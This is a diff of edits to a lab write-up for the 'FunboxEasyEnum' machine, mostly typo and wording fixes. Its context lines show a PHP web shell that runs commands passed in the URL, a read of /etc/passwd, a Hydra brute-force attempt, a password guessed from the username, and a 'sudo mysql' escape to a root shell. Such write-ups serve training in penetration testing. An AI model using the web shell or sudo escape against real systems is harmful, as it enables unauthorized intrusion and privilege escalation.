@@ -79,7 +79,7 @@ I create a file named `shell.php` with the content:
 <?php system($_GET['cmd']) ?>
 ```
 
-I then upload it to the machine
+I then upload it to the website
 
 <img width="1803" height="668" alt="image" src="https://github.com/user-attachments/assets/1ab3faa6-d3d7-409a-a3f0-2ac7164b6d16" />
 
@@ -115,7 +115,7 @@ www-data@lab-pg-ubuntu18-funboxeasyenum-201-029:/var/www/html$
 
 ```
 
-I the spawn interactive shell
+I spawn interactive shell
 
 ## Lateral movement
 
@@ -154,9 +154,9 @@ Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-12 13:10:
 
 ```
 
-Oh shit, that’s gonna be a lot of try, I fall back to enumeration
+Oh shit, that’s gonna be a lot of try, I fall back to enumerations
 
-Checking `/etc/passwd` , poor me fails to do that earlier
+Checking `/etc/passwd`, poor me fails to do that earlier
 
 ```bash
 www-data@lab-pg-ubuntu18-funboxeasyenum-201-029:/home$ cat /etc/passwd
@@ -256,7 +256,7 @@ Lol, I have no special access… seems I lost in rabbit hole again
 
 Well, it common with proven ground labs, username is going to be same as password(from previous lab lab exprience)
 
-Trying my lock I figure out that goat password is `goat` (the user is might truly be a goat for using such password)
+Trying my luck, I figure out that goat password is `goat` (the user might truly be a goat for using such password)
 
 ```bash
 oracle@lab-pg-ubuntu18-funboxeasyenum-201-029:/$ su goat
@@ -281,7 +281,7 @@ Running `sudo -l` shows `goat` have permission to run `mysql` as root
 
 ## Privilege Escalation
 
-We can drop shell using `mysql`
+We can drop root shell using `mysql`:
 
 ```bash
 goat@lab-pg-ubuntu18-funboxeasyenum-201-029:/$ sudo mysql -e '\! /bin/sh'
